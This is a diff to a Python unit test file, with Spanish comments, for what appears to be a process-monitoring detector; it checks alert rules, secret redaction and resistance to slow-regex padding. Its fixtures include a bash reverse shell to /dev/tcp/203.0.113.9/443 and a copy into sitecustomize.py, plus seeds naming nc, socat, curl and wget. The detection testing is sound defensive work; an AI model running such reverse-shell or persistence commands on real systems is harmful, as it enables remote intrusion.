@@ -557,9 +557,22 @@ class NoiseTest(Base):
         t = self.tracker("linux")
         for pad in (3000, 100_000):
             t.process({**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "cmd": "bash -c : " + "x" * pad + f" {secret}; bash -i >& /dev/tcp/203.0.113.9/443 0>&1", "owner": "usuario"}, 8)
+            self.assertEqual("NIX-035" in self.alerts(), pad == 100_000)  # no se leyó entera: se dice
             self.assertIn("/dev/tcp/", json.loads(self.alerts()["NIX-001"]["evidence"])["Fragment"])
             self.assertNotIn(secret, json.dumps([dict(a) for a in self.alerts().values()], default=str))
             self.store.db.execute("DELETE FROM alerts")
+
+    def test_relleno_que_frena_o_separa(self):
+        t = self.tracker("linux")
+        for head, fill in (("tee ", "\n"), ("tee ", " \t"), ("find ", "\t"), ("gpg", "\n"), ("wget", "\n"), ("grep ", "r"), ("echo ", ">"), ("gcloud", "1"), ("socat ", "a"), ("rm ", "rm ")):
+            start = time.perf_counter()
+            t.process({**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "cmd": (head + fill * 32768)[:32768], "owner": "usuario"}, 8)
+            self.assertLess(time.perf_counter() - start, 3, (head, fill))  # la primera llegó a tardar 30 s
+        self.store.db.execute("DELETE FROM alerts")
+        t.process({**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "cmd": "cp" + " " * 5000 + "/tmp/a" + "\n " * 500 + "sitecustomize.py", "owner": "usuario"}, 8)
+        self.assertNotIn("NIX-022", self.alerts())  # son dos órdenes
+        t.process({**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "cmd": "cp /tmp/a" + " " * 5000 + "sitecustomize.py", "owner": "usuario"}, 8)
+        self.assertIn("NIX-022", self.alerts())
 
     def test_reglas_con_textos_enormes(self):
         for seed in ("openssl enc -d ", "copy ", "copy system32\\cmd.exe ", "wget x|node -e ", "base64 -d | ", "chmod +x ", "ps ", "\\", "mv ", "nc ", "curl ", "\t"):
